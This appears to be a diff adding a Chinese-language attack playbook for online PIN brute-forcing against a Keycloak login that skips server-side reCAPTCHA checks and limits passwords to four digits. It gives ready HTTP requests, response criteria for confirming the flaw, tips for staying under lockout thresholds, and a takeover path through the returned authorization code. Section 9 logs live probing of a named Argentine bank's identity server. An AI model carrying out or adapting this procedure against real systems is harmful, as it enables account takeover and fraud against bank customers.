@@ -1,0 +1,119 @@
+# Keycloak 自定义主题 IdP 登录表单：reCAPTCHA 未服务端前置校验 + 无频控 + 4 位数字口令策略
+
+> 本系列条目为通用打法模板，主机名以占位符给出（&lt;IDP_HOST&gt; / &lt;SPA_HOST&gt;），实际地址见条目的 asset_target。
+
+## 0. 原理与适用面
+
+- 目标为 Keycloak，部署在 `/auth` 前缀，realm 与 client_id 为公开 OIDC 客户端（从 SPA 的 authorize 跳转即可拿到）。
+- 登录页是**自定义主题**：HTML 里渲染了 reCAPTCHA（`recaptchaSiteEnabled = true` + `recaptchaSiteKey`），但服务端登录动作（`login-actions/authenticate`）**不把 `g-recaptcha-response` 当作前置条件**，为空也直接进入凭据校验。
+- 结果是：任何脚本都能无限次提交「用户名 + DNI + 口令」，失败只回一句通用错误；再叠加目标侧口令策略极弱（4 位数字，10^4），在线爆破从「不现实」变成「几千次请求」。
+- 本条**不提供用户名枚举面**（不存在用户与真实 DNI 响应同形）。有效用户名需从别处获得（前端 bundle、注册/找回流程、同域其它泄漏面、社工）。
+
+## 1. 前置条件
+
+| 项 | 要求 |
+|---|---|
+| 网络 | 公网可达 `<IDP_HOST>`；**必须 `curl --noproxy '*'`**（本机 HTTP 代理会导致连接被重置，表现为 HTTP 000） |
+| 凭据 | 无（全程匿名） |
+| 会话 | 必须在同一 `AUTH_SESSION_ID` 会话内，先 GET authorize 拿到 `session_code`/`execution`/`tab_id`，再立即 POST |
+| 已知 | 公开 `client_id`、`redirect_uri`；一个有效 `username` + `document_id`(DNI) |
+| 噪声 | 单次验证连打 ≤8 次即停；达到 Keycloak 默认 30 次阈值可能触发临时禁用，一旦出现即停止 |
+
+## 2. 步骤一：取登录表单与会话
+
+```http
+GET /auth/realms/<REALM>/protocol/openid-connect/auth?client_id=<CLIENT_ID>&redirect_uri=<URLENC_REDIRECT>&response_type=code&scope=openid&state=st1&code_challenge_method=S256&code_challenge=E9Melhoa2OwvFrEMTJguCHaoeK1t8URWbuGJSstw-cM HTTP/1.1
+Host: <IDP_HOST>
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+Accept: text/html,application/xhtml+xml
+```
+
+判据（三件套都要命中）：
+
+1. `HTTP/1.1 200 OK`，HTML 体积在 20~30KB 量级（自定义主题登录页）；
+2. 存在 `<form id="kc-form-login" action="https://<IDP_HOST>/auth/realms/<REALM>/login-actions/authenticate?session_code=...&execution=<UUID>&client_id=<CLIENT_ID>&tab_id=...">`；
+3. 页面内 JS 变量：`recaptchaSiteEnabled = true;`、`recaptchaSiteKey=<SITEKEY>`。
+
+同时响应会 `Set-Cookie: AUTH_SESSION_ID=...`（curl 记得 `-c`），后续 POST 必须带。
+
+## 3. 步骤二：空 reCAPTCHA 提交（核心判据）
+
+```http
+POST /auth/realms/<REALM>/login-actions/authenticate?session_code=<SESSION_CODE>&execution=<EXECUTION>&client_id=<CLIENT_ID>&tab_id=<TAB_ID> HTTP/1.1
+Host: <IDP_HOST>
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+Content-Type: application/x-www-form-urlencoded
+Cookie: AUTH_SESSION_ID=<AUTH_SESSION_ID>
+
+document_id=<DNI>&username=<USERNAME>&password=<WRONG_PW>&credentialId=&g-recaptcha-response=
+```
+
+- **成功（缺陷成立）**：`HTTP 200`，返回通用凭据错误页（西语环境实测为「Usuario y/o clave incorrectos / Verificá tus datos e intentalo de nuevo」），**不出现**任何 recaptcha / invalid-token / "Please verify" 相关文案。
+- **失败（已修复）**：返回验证码错误（Keycloak 常见文案 `Invalid verification code` / `Please verify the reCAPTCHA`），即服务端确实做了前置校验。
+
+## 4. 步骤三：枚举差异对照（证明失败响应不可区分）
+
+用同一会话（或重新取会话）改两组：
+
+```http
+document_id=00000000&username=zznotexist01&password=Zz1!aaaa&g-recaptcha-response=
+document_id=99999999&username=zznotexist02&password=Zz1!zbbb&g-recaptcha-response=
+```
+
+- 判据：三组（真实 DNI + 假用户名、假 DNI + 假用户名）响应**归一化后字节数几乎一致**（实测 25669 / 25671 / 25899 B，差 2B 级别来自会话/隐藏字段随机值），错误文案相同 → 无用户名/账号枚举差异，也不存在 captcha 拦截。
+- 若长度或文案明显不同（如出现「usuario no existe」「cuenta bloqueada」），则该站有枚举面，可另立条目。
+
+## 5. 步骤四：频控探测（低噪声）
+
+对同一 `DNI + username` 连续提交错误口令，**8 次为限**，逐次记录状态码与响应长度：
+
+- 全程 `200` + 同一错误页、无 `429`、无 `Account temporarily disabled` / `Account is disabled` 文案 → 「无频控/无锁定」初步成立。
+- 一旦出现 429 或临时禁用文案 → **「无频控」结论不成立**，本条降级为「仅 captcha 未前置」；不要继续打。
+
+## 6. 步骤五：口令策略取证（决定是否值得爆破）
+
+目标侧常有一个匿名可读的校验规则接口，按其实际路径取（本例形如 `<SPA_HOST>/obi/usuarios/api/reglas-validacion/<DNI>`）：
+
+```http
+GET /obi/usuarios/api/reglas-validacion/<DNI> HTTP/1.1
+Host: <SPA_HOST>
+```
+
+返回示例（结构，非原文）：
+
+```json
+{"usuario":[{"regex":"^(?!\\s*$).{8,15}$","message":"Entre 8 y 15 caracteres"}],
+ "clave":[{"regex":"^\\d{4}$","message":"Solo 4 números"}]}
+```
+
+判据：`clave` 的 regex 若是 `^\d{4}$` 之类 → 口令空间仅 10^4（0000–9999），配合无限次校验，在线校验成本约 5000 次中位命中。
+
+## 7. 成功/失败判读汇总
+
+| 现象 | 结论 |
+|---|---|
+| 200 + 通用错误页 + 无 recaptcha 文案 | captcha 未前置，校验可继续 |
+| 200/302 + 跳转回 redirect_uri（带 `code=`） | **口令命中**，拿到授权码 → 换 token 即接管该用户会话 |
+| 200 + `Invalid verification code` | 服务端已前置校验 captcha，本条不成立 |
+| 429 / `Account temporarily disabled` | 有频控或锁定，停止，改判为「仅 captcha 缺失」 |
+| HTTP 000 / 连接重置 | 未加 `--noproxy '*'`，或被边缘设备（Akamai/F5）丢包 |
+| 404 `Page not found` / `Realm does not exist` | realm 或 client_id 写错；先重取 authorize URL |
+
+## 8. 常见踩坑
+
+- **直接打 `/protocol/openid-connect/token` 的 password grant**：与本文不是同一条面。token 端点常被边缘设备整段切断（HTTP 000），而浏览器表单流程（`login-actions/authenticate`）通常存活。两条路径要分别测。
+- **复用上一轮的 `execution` 值**：Keycloak 每次 GET authorize 都会生成新的 `execution`，旧值 POST 回来会 400/重渲染。
+- **丢失 `AUTH_SESSION_ID` cookie**：服务端会当作新会话，表现为直接 302 回 authorize 或 400。
+- **把通用错误页当成「账号不存在」**：必须做假 DNI 对照，否则会把正常失败误判成枚举。
+- **循环打满几十次**：可能触发 Keycloak 临时锁定并污染后续验证；≤8 次即可下初步结论。
+- **口令正确后才校验 captcha** 这种实现无法完全排除，但即便如此，「省略 token 无限校验口令」仍然成立，缺陷性质不变。
+
+## 9. 本次实测记录（判定依据）
+
+- 目标 `idpaut.supervielle.com.ar` / realm `spv-digital` / client `obi-usuarios`（asset_target 字段）。
+- GET authorize → 200，24470B，`recaptchaSiteEnabled = true`，sitekey `6LcvXvwrAAAAABfhe0l8VH0fvrbhTFC6bNfvGHBU`，form action 含 `execution` UUID。
+- 空 `g-recaptcha-response` POST → 200，25897B，「Usuario y/o clave incorrectos」，无 captcha 相关错误。
+- 不存在用户对照（document_id 00000000/99999999 + 假用户名）→ 200，25897–25899B，同一错误页。
+- 同 DNI 连续 8 次错误口令 → 无 429、无锁定文案（未打满 30 次阈值，故标注为「初步」）。
+- 匿名读 `reglas-validacion` → `clave` regex 为 `^\d{4}$`（Solo 4 números），口令空间 10^4。
+- 局限（必须随条目传递）：未拿到有效用户名，未实际爆破；「无频控」只测到 8 次；若 30 次阈值触发锁定则结论降级。
